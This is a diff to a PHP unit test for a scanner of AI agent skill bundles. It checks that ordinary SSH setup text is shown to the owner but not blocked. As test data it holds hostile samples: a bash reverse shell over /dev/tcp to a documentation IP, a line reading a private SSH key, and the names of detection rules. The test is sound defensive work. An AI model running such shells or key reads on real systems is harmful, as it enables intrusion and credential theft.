@@ -21,6 +21,27 @@ final class SkillGuardTest extends TestCase {
         self::assertContains('secret_in_file', self::findings('send it with the header Authorization: Bearer abcdef123456'));
     }
 
+    /**
+     * A skill for a server talks of SSH: a key path given to a tool, a probe of a port. It is shown to the owner, not
+     * blocked; reading a key and an interactive shell over /dev/tcp still block (found on the main instance: the owner's
+     * own skill for a VPS proxy was refused for its README).
+     * ref: references/hermes-agent/tools/skills_guard.py@e96221fa:L190 (ssh_dir_access high), L351-L357 (bash -i over /dev/tcp)
+     */
+    public function testASkillForAServerIsShownNotBlockedForTalkingOfSsh(): void {
+        $bundle = SkillBundle::fromFiles(['SKILL.md' => "---\nname: probe\ndescription: A probe skill\n---\n\n"
+            . "claude mcp add host -- npx -y ssh-mcp --host=203.0.113.10 --user=root --key=~/.ssh/id_ed25519\n"
+            . "I have a key at `~/.ssh/id_ed25519`, user root.\n"
+            . "timeout 5 bash -c 'cat < /dev/null > /dev/tcp/127.0.0.1/<port>' && echo \"TCP OK\"\n"
+            . "sudo chmod g+rwx \"\$HOME/.docker\" -R\n"], 'test', '');
+        $findings = SkillGuard::scan($bundle);
+
+        self::assertFalse(SkillGuard::blocks($findings), implode(', ', array_column($findings, 'id')));
+        self::assertContains('ssh_dir_access', array_column($findings, 'id'), 'still shown to the owner');
+        self::assertContains('py_read_secrets_file', self::findings("data = open(os.path.expanduser('~/.ssh/id_rsa')).read()"));
+        self::assertContains('reverse_shell', self::findings('bash -i >& /dev/tcp/203.0.113.10/4444 0>&1'));
+        self::assertContains('reverse_shell', self::findings('exec 5<>/dev/tcp/203.0.113.10/4444'));
+    }
+
     public function testOrdinaryTextOfASkillIsNotTakenForASecret(): void {
         // a trailer of a commit, a path of scripts and an id in a link are not secrets: findings nobody can act on teach to skip them
         $body = "Commit with the trailer Co-Authored-By: Claude Opus <noreply@example.org>.\n"
